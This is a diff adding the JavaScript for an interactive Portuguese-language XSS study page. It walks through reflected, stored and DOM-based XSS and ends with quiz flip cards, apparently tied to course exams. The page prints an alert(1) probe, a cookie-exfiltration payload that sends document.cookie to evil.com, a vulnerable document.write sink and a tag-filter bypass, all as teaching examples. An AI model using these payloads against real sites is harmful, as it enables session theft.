+function buildFlips(containerId, items){
+  var c = el(containerId);
+  items.forEach(function(it){
+    var card = document.createElement('div');
+    card.className = 'flip-card';
+    card.innerHTML = '<p class="q">' + it.q + '<br><span class="flip-hint">(clique pra ver a resposta)</span></p>' +
+      '<div class="a"><span class="verdict ' + it.v + '">' + it.v.toUpperCase() + '</span><br>' + it.a + '</div>';
+    card.addEventListener('click', function(){ card.classList.toggle('open'); });
+    c.appendChild(card);
+  });
+}
+
+// ===================================================================
+// walkthrough refletido — toggle (baseline / html / script)
+// ===================================================================
+var REFL_STEPS = {
+  baseline: {
+    title: '1. Baseline — requisição normal',
+    body: '<div class="mono-block">GET /buscar.do?busca=teste123 HTTP/1.1</div>' +
+      '<div class="mono-block">Você buscou por: teste123</div>' +
+      '<p style="font-size:.86rem;">Comportamento normal, sem indício de vulnerabilidade ainda.</p>'
+  },
+  html: {
+    title: '2. Teste de injeção HTML — o teste decisivo',
+    body: '<div class="mono-block">GET /buscar.do?busca=&lt;b&gt;teste123&lt;/b&gt; HTTP/1.1</div>' +
+      '<p style="font-size:.86rem;">Se a resposta renderiza "teste123" em <b>negrito</b> em vez de mostrar as tags literalmente, já é injeção de HTML — ainda que pareça inofensiva nesse estado.</p>'
+  },
+  script: {
+    title: '3. Teste de execução de código — prova definitiva',
+    body: '<div class="mono-block">GET /buscar.do?busca=<span class="hl">&lt;script&gt;alert(1)&lt;/script&gt;</span> HTTP/1.1</div>' +
+      '<p style="font-size:.86rem;">Se o <code>alert(1)</code> dispara no navegador, não é mais só injeção de marcação — é execução de JavaScript arbitrário.</p>'
+  }
+};
+function renderRefl(k){ el('reflDemo').innerHTML = REFL_STEPS[k].title ? '<h3 style="margin-top:0;">' + REFL_STEPS[k].title + '</h3>' + REFL_STEPS[k].body : REFL_STEPS[k].body; }
+document.querySelectorAll('#reflToggle .toggle-btn').forEach(function(b){
+  b.addEventListener('click', function(){
+    document.querySelectorAll('#reflToggle .toggle-btn').forEach(function(x){ x.classList.remove('on'); });
+    b.classList.add('on');
+    renderRefl(b.dataset.k);
+  });
+});
+renderRefl('baseline');
+
+// ===================================================================
+// stepper: ataque refletido completo (sequestro de sessão)
+// ===================================================================
+var ATK_BOXES = [{ic:'📧',label:'Link forjado'},{ic:'👆',label:'Vítima clica'},{ic:'🌐',label:'theffz.net responde'},{ic:'⚙️',label:'Script executa'},{ic:'📤',label:'Cookie vai pra evil.com'}];
+makeStepper({
+  tagId:'reflAtkTag', titleId:'reflAtkTitle', bodyId:'reflAtkBody', prevId:'reflAtkPrev', nextId:'reflAtkNext', dotsId:'reflAtkDots',
+  steps:[
+    {title:'1. O atacante controla evil.com, a vítima usa theffz.net', body:
+      flowDiagram(ATK_BOXES, 0, 'O atacante forja um link para theffz.net contendo o payload, e induz a vítima a clicar (ex.: por e-mail).')
+    },
+    {title:'2. A vítima clica no link', body:
+      flowDiagram(ATK_BOXES, 1, 'A requisição parte do navegador da vítima, pra theffz.net — o domínio legítimo, nunca pra evil.com diretamente.')
+    },
+    {title:'3. theffz.net devolve o payload na resposta', body:
+      flowDiagram(ATK_BOXES, 2, 'Por ser XSS refletido, o payload enviado na própria requisição volta ecoado na resposta HTTP de theffz.net.') +
+      '<div class="mono-block">&lt;script&gt;window.location="https://evil.com/a.php?c="+document.cookie&lt;/script&gt;</div>'
+    },
+    {title:'4. window — a janela aberta em theffz.net', body:
+      flowDiagram(ATK_BOXES, 3, null) +
+      '<p style="font-size:.86rem;"><code>window</code> é a janela/aba do navegador atualmente aberta em <code>theffz.net</code> — foi a resposta desse domínio que trouxe o script.</p>'
+    },
+    {title:'5. window.location — a única forma de redirecionar via JS', body:
+      '<p style="font-size:.86rem;"><code>window.location</code> é a URL onde essa janela está. Atribuir um novo valor a ela dispara uma nova navegação — e essa é a <b>única forma</b> de redirecionar via JavaScript numa aplicação web: não existe "comando" pra isso fora do protocolo HTTP, só uma nova requisição disparada pelo próprio navegador.</p>'
+    },
+    {title:'6. document.cookie — cookies do domínio onde o script rodou', body:
+      '<p style="font-size:.86rem;"><code>document</code> é o DOM da página aberta <b>naquele momento</b> — o DOM de <code>theffz.net</code>, porque foi lá que o script foi injetado e executado. Logo, <code>document.cookie</code> retorna os cookies acessíveis via JS <b>daquele domínio especificamente</b>.</p>'
+    },
+    {title:'7. Resultado: requisição cross-site com o cookie embutido', body:
+      flowDiagram(ATK_BOXES, 4, 'O navegador da vítima dispara uma nova requisição HTTP, de theffz.net pra evil.com, levando o cookie de sessão embutido na query string.') +
+      '<p style="font-size:.86rem;">É essa técnica, literalmente, que dá nome a "cross-site scripting" — dado de uma origem entregue a outra através de um script injetado.</p>'
+    }
+  ]
+});
+
+// ===================================================================
+// nuances — chips
+// ===================================================================
+var NUANCES = [
+  {k:'HttpOnly mitigaria isso?', d:'Sim, especificamente esse payload — se o cookie for HttpOnly, document.cookie não vai incluí-lo (o navegador retém cookies HttpOnly do acesso via JS), então o valor exfiltrado fica vazio pra esse cookie. Mas isso não corrige o XSS — só neutraliza essa forma específica de exploração.'},
+  {k:'Esse payload é "muito primitivo"', d:'O mesmo princípio permite algo muito mais poderoso: o script injetado pode fazer requisições completas pra theffz.net, capturar as respostas e mandar pra evil.com, repetidamente — o atacante literalmente navega através do usuário na aplicação alvo, agindo como ele via o script injetado, mesmo com HttpOnly ativo (porque nesse modelo o atacante nunca precisa do valor do cookie em si, só precisa que o código continue rodando no navegador da vítima). Existe framework pronto pra isso: BeEF (Browser Exploitation Framework).'},
+  {k:'Isso é phishing?', d:'Não — phishing é só a técnica de entrega/engano (induzir o clique). O bug real mora em theffz.net, na falta de tratamento de saída, independente da técnica de engenharia social usada para entregar o link.'}
+];
+var nuanceRow = el('nuanceChipRow');
+NUANCES.forEach(function(it){
+  var c = document.createElement('div');
+  c.className = 'chip';
+  c.textContent = it.k;
+  c.addEventListener('click', function(){
+    document.querySelectorAll('#nuanceChipRow .chip').forEach(function(x){ x.classList.remove('on'); });
+    c.classList.add('on');
+    el('nuanceChipDetail').textContent = it.d;
+  });
+  nuanceRow.appendChild(c);
+});
+
+// ===================================================================
+// stepper: persistido
+// ===================================================================
+var PERS_BOXES = [{ic:'✍️',label:'A posta comentário'},{ic:'💾',label:'Salvo no banco'},{ic:'🌐',label:'blog.php responde a B'},{ic:'⚙️',label:'Script executa em B'}];
+makeStepper({
+  tagId:'persTag', titleId:'persTitle', bodyId:'persBody', prevId:'persPrev', nextId:'persNext', dotsId:'persDots',
+  steps:[
+    {title:'1. Usuário A (atacante) posta o comentário', body:
+      flowDiagram(PERS_BOXES, 0, 'O payload entra numa requisição comum de cadastro — nada ecoa ainda, nada executa ainda.') +
+      '<div class="mono-block">POST /blog.php?id=10\nComentario: &lt;script&gt;...&lt;/script&gt;</div>' +
+      '<p style="font-size:.86rem;">A aplicação salva o comentário, payload incluído, no banco de dados.</p>'
+    },
+    {title:'2. O payload fica salvo, à espera de qualquer visitante', body:
+      flowDiagram(PERS_BOXES, 1, 'Entre o cadastro e a execução pode passar qualquer tempo — o payload só espera no banco.') +
+      '<p style="font-size:.86rem;">Diferença-chave em relação ao refletido: não existe mais "link forjado" nem "vítima precisa clicar" — o payload já está salvo, pronto pra ser servido a quem acessar a página normalmente.</p>'
+    },
+    {title:'3. Usuário B acessa a página normalmente, mais tarde', body:
+      flowDiagram(PERS_BOXES, 2, 'theffz do blog monta a resposta incluindo o comentário salvo — é aqui que o payload sai do banco e entra na resposta HTTP.') +
+      '<div class="mono-block">GET /blog.php?id=10 HTTP/1.1</div>' +
+      '<p style="font-size:.86rem;">Em algum momento, usuário B acessa <code>blog.php?id=10</code> normalmente — <b>sem ter clicado em nenhum link malicioso</b> — e a resposta inclui o comentário injetado.</p>'
+    },
+    {title:'4. O script executa no navegador de B', body:
+      flowDiagram(PERS_BOXES, 3, 'A partir daqui, qualquer ataque possível no refletido também é possível aqui — rouba cookie, navega como B via BeEF, etc.') +
+      '<p style="font-size:.86rem;">O comentário injetado executa no navegador de B a partir daí — e vai continuar executando pra todo visitante seguinte da página, não só pra B.</p>'
+    }
+  ]
+});
+
+// ===================================================================
+// stepper: DOM-based — onde o payload entra e onde é executado
+// ===================================================================
+var DOM_BOXES = [{ic:'🔗',label:'URL forjada'},{ic:'👆',label:'Vítima clica'},{ic:'📦',label:'SPA já carregada responde'},{ic:'📝',label:'JS lê document.location'},{ic:'⚙️',label:'document.write executa'}];
+makeStepper({
+  tagId:'domTag', titleId:'domTitle', bodyId:'domBody', prevId:'domPrev', nextId:'domNext', dotsId:'domDots',
+  steps:[
+    {title:'1. O atacante forja a URL com o payload no parâmetro', body:
+      flowDiagram(DOM_BOXES, 0, 'O payload entra num dado que o cliente vai ler sozinho depois — aqui, o parâmetro message da própria URL.') +
+      '<div class="mono-block">http://mdsec.net/error/18/Error.ashx?message=<span class="hl">&lt;script&gt;alert(\'xss\')&lt;/script&gt;</span></div>'
+    },
+    {title:'2. A vítima clica — mas o servidor nunca vê o payload', body:
+      flowDiagram(DOM_BOXES, 1, 'Diferente do refletido: o navegador pode nem mandar esse trecho da URL ao servidor (ex.: fragmento depois de #), ou o servidor devolve a página sem olhar pro parâmetro.')
+    },
+    {title:'3. O servidor devolve a SPA já carregada, sem o payload na resposta', body:
+      flowDiagram(DOM_BOXES, 2, 'Esta é a diferença estrutural: aqui o servidor manda o mesmo HTML/JS de sempre — o payload não está em nenhuma parte da resposta HTTP.') +
+      '<p style="font-size:.86rem;">É exatamente por isso que, no "ver código-fonte" da página, o payload nunca aparece — porque ele nunca passou pelo servidor.</p>'
+    },
+    {title:'4. O script já carregado lê document.location', body:
+      flowDiagram(DOM_BOXES, 3, 'O JavaScript que já está na página (não um script injetado pelo servidor) é quem busca o dado — da URL atual, de um #fragmento, ou de um JSON assíncrono.') +
+      '<div class="mono-block">var url = document.location;\nurl = unescape(url);\nvar message = url.substring(url.indexOf(<span class="hl">\'message=\'</span>) + 8, url.length);\n<span class="hl">document.write(message);</span></div>'
+    },
+    {title:'5. document.write escreve o payload no DOM — e ele executa', body:
+      flowDiagram(DOM_BOXES, 4, 'O código roda porque o próprio cliente o escreveu no DOM, sem nenhuma requisição nova ao servidor — o servidor nunca teve contato com esse valor, em nenhum momento.')
+    }
+  ]
+});
+
+
+var XSS_FLIPS = [
+  {q:'Pra atacar outra pessoa com XSS refletido, o atacante precisa alterar o próprio DOM?', v:'falso', a:'Não — essa é a diferença chave: se você editar sua própria página, só muda sua própria experiência. O ataque a distância funciona porque o atacante manda um link, e é a requisição da vítima que inclui o payload na resposta dela.'},
+  {q:'HttpOnly corrige a vulnerabilidade de XSS?', v:'falso', a:'Não — HttpOnly só neutraliza o payload específico de roubo de cookie via document.cookie. Com BeEF, o atacante nem precisa do cookie: navega como a vítima diretamente, mesmo com HttpOnly ativo.'},
+  {q:'Phishing é a vulnerabilidade, no ataque de sequestro de sessão via XSS?', v:'falso', a:'Não — phishing é só a técnica de entrega/engano (induzir o clique). O bug real está na aplicação, na falta de tratamento de saída.'},
+  {q:'XSS persistido tem um conjunto de ataques diferente do refletido?', v:'falso', a:'"Todos os ataques possíveis na variante refletida também estão na variante persistida" — só muda a forma de entrega do payload (uma requisição salva o dado, outra posterior o entrega).'},
+  {q:'No DOM-based, o servidor chega a ver o payload em algum momento (entrada ou saída)?', v:'falso', a:'Não, nunca — nem na entrada nem na saída. É o próprio JavaScript já carregado no cliente que lê a URL/JSON e escreve no DOM, sem o servidor participar.'},
+  {q:'XSS é um problema de validação de entrada?', v:'falso', a:'Não — é um problema de validação de SAÍDA. O backend não interpreta HTML de verdade; o problema é o servidor devolver o dado sem diferenciar "pra exibir" de "pra interpretar".'},
+  {q:'Filtrar/remover a tag <script> na entrada é uma defesa robusta contra XSS?', v:'falso', a:'Não — é contornável (ex.: <scr<script>ipt> colapsa de volta) e às vezes indesejável (sites como o StackOverflow precisam exibir código de verdade na página).'},
+  {q:'URL encoding e HTML Entities resolvem o mesmo problema?', v:'falso', a:'Não — são dois encodings pra dois problemas diferentes: URL encoding resolve ambiguidade de transporte na query string; HTML Entities resolve exibição segura no corpo HTML.'},
+  {q:'XSS e CSRF têm a mesma causa raiz? (AV1 2024.1, Q04)', v:'falso', a:'Falsa, segundo o gabarito oficial. XSS = o navegador confia no servidor (falta de sanitização de saída). CSRF = o servidor confia no navegador (assume que qualquer requisição com o cookie certo foi intencional). São direções de confiança opostas.'},
+  {q:'Tudo que é possível com XSS também é possível com CSRF, e vice-versa? (AV1 2023.1, Q07)', v:'falso', a:'Não é via de mão dupla. CSRF é blind por construção (Same-Origin Policy impede ler a resposta) — só dispara ação. XSS roda na própria origem: lê o DOM, cookies sem HttpOnly, e lê as respostas. XSS faz tudo que CSRF faz, e mais; o inverso não vale.'}
+];
+buildFlips('xssFlip', XSS_FLIPS);
+</script>
+</body>
+</html>
